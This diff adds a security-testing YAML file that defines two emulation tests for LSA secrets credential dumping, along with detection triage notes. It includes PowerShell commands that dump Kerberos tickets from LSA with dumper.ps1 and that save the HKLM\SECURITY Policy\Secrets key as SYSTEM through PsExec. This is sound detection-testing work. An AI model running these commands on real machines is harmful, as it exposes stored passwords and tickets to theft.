@@ -1,0 +1,99 @@
+attack_technique: T1003.004
+display_name: 'OS Credential Dumping: LSA Secrets'
+tactics:
+  - credential-access
+description: Adversaries with SYSTEM rights read LSA secrets (service account passwords, cached domain keys) from
+  the SECURITY hive or LSA itself.
+defenses:
+  - Credential Guard, and not running services as privileged domain accounts.
+  - Alerting on SECURITY hive saves and on SYSTEM token theft.
+tests:
+  - id: a8940256-1af7-4c38-9302-ab294d0c8077
+    name: Kerberos tickets dumped from LSA with dumper.ps1
+    description: Runs MzHmO's dumper.ps1, which takes a SYSTEM token and asks LSA for the Kerberos tickets of every
+      logon session.
+    source:
+      type: art
+      art_guid: 2dfa3bff-9a27-46db-ab75-7faefdaca732
+      art_name: Dump Kerberos Tickets from LSA using dumper.ps1
+      changes: The script comes from the manifest pinned to the commit ART uses (ART loads it with IEX from GitHub);
+        the tickets are base64 credentials, so the output stays out of reports; success checks tickets were enumerated.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: powershellkerberos-dumper
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $out = & { . "#{tool:powershellkerberos-dumper}" } 6>&1 *>&1 | Out-String
+        $n = ([regex]::Matches($out, "Service Name")).Count
+        Write-Output "dumper.ps1 enumerated $n ticket(s) (output kept private)"
+        if ($out -notmatch "Enumerated") { exit 1 }
+        exit 0
+    success_criteria: dumper.ps1 enumerates the logon sessions' tickets.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: reg save of HKLM\SECURITY (or its Policy\Secrets key), especially run as SYSTEM through PsExec; processes
+        taking SYSTEM tokens and calling LsaCallAuthenticationPackage to read Kerberos tickets for other sessions.
+      false_positives: Backup software saves registry hives as SYSTEM; interactive or PsExec-driven saves of SECURITY
+        are not legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1003/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.004/T1003.004.yaml
+
+  - id: ab994448-f32b-4f4f-b551-ac465f558162
+    name: LSA secrets key saved with reg save as SYSTEM through PsExec
+    description: Uses PsExec -s to run reg save HKLM\security\policy\secrets as SYSTEM, saving the LSA secrets (service
+      account passwords, cached keys) to a file.
+    source:
+      type: art
+      art_guid: 55295ab0-a703-433b-9ca4-ae13807de12f
+      art_name: Dumping LSA Secrets
+      changes: PsExec comes from the hash-pinned manifest; the hive goes to an admin-only folder, stays out of reports
+        and is deleted in cleanup (ART writes it to TEMP); success checks the hive file was written.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: psexec
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1003.004" | Out-Null
+        & "#{tool:psexec}" -accepteula -nobanner -s reg save HKLM\security\policy\secrets "$env:TEMP\simtest-T1003.004\secrets" /y 2>&1 | Out-String
+        if (-not (Test-Path "$env:TEMP\simtest-T1003.004\secrets") -or (Get-Item "$env:TEMP\simtest-T1003.004\secrets").Length -eq 0) { exit 1 }
+        Write-Output "LSA secrets key saved ($((Get-Item "$env:TEMP\simtest-T1003.004\secrets").Length) bytes, kept private)"
+        exit 0
+    success_criteria: The saved hive exists.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1003.004" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1003.004")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: reg save of HKLM\SECURITY (or its Policy\Secrets key), especially run as SYSTEM through PsExec; processes
+        taking SYSTEM tokens and calling LsaCallAuthenticationPackage to read Kerberos tickets for other sessions.
+      false_positives: Backup software saves registry hives as SYSTEM; interactive or PsExec-driven saves of SECURITY
+        are not legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1003/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.004/T1003.004.yaml
